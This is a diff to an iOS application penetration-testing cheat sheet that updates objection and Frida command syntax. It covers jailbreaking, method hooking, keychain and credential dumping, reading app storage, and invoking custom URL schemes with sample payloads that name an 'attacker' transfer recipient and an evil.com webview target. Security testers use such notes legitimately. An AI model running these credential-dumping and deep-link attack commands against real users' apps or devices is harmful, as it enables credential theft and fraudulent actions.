@@ -46,7 +46,7 @@ codesign -d --entitlements :- "$B" 2>/dev/null
 ```bash
 # Jailbroken device: install Frida via Sileo/Cydia (repo https://build.frida.re), then over USB:
 frida-ps -Uai
-objection -g com.target.app explore
+objection -n com.target.app start
 # Non-jailbroken: Frida 17.4+ CoreSimulator backend talks to the iOS Simulator; or sideload gadget build.
 # Modern jailbreak for checkm8 devices:
 palera1n -f                                        # tether/rootless per device+iOS
@@ -55,13 +55,13 @@ palera1n -f                                        # tether/rootless per device+
 ## 4. Frida / Objection
 
 ```bash
-objection -g com.target.app explore
+objection -n com.target.app start
 # inside the REPL:
 #   ios hooking list classes
-#   ios hooking search methods <keyword>
-#   ios hooking watch method "-[LoginVC doLogin:]" --dump-args --dump-backtrace --dump-return
+#   ios hooking search <keyword>                 # objection 1.12: one 'search' (--only-classes)
+#   ios hooking watch "-[LoginVC doLogin:]" --dump-args --dump-backtrace --dump-return
 #   ios keychain dump            # + accessibility class per item (kSecAttrAccessible...)
-#   ios nsurlsession dump        # live request/response capture
+#   ios nsurlcredentialstorage dump   # credentials cached in NSURLCredentialStorage
 #   ios cookies get
 #   ios pasteboard monitor       # flag secrets copied to UIPasteboard.general
 #   ios plist cat Library/Preferences/com.target.app.plist
@@ -76,8 +76,8 @@ frida-trace -U -f com.target.app -m '-[* *jailbr*]' -m '-[NSFileManager fileExis
 
 ```bash
 # Invoke a custom scheme (schemes are NOT namespaced — any app can send them)
-objection -g com.target.app explore -s "ios url open target://transfer?to=attacker&amount=1"
-objection -g com.target.app explore -s "ios url open target://webview?url=//evil.com"
+xcrun simctl openurl booted 'target://transfer?to=attacker&amount=1'   # Simulator build
+uiopen 'target://webview?url=//evil.com'           # jailbroken device shell (uikittools-ng); or tap a link in Safari/Notes
 # Sinks to hunt in class-dump/Hopper:
 #   application:openURL:options:  application:handleOpenURL:  SwiftUI onOpenURL
 #   application:continueUserActivity:restorationHandler:  (Universal Links)
@@ -88,10 +88,10 @@ curl -s https://<domain>/.well-known/apple-app-site-association | jq .
 ## 6. Storage & keychain
 
 ```bash
-objection -g com.target.app explore -s "ios keychain dump"      # review accessibility class = finding
+objection -n com.target.app start -s "ios keychain dump"      # review accessibility class = finding
 # On jailbroken device:
 keychain_dumper                                                  # ptoomey3/keychain-dumper
-objection -g com.target.app explore -s "env"                     # -> container paths, then:
+objection -n com.target.app start -s "env"                     # -> container paths, then:
 plutil -p <container>/Library/Preferences/com.target.app.plist   # NSUserDefaults (tokens wrongly here)
 sqlite3 <container>/Documents/db.sqlite .tables                  # Core Data
 strings <container>/Documents/default.realm | head              # Realm (unencrypted?)
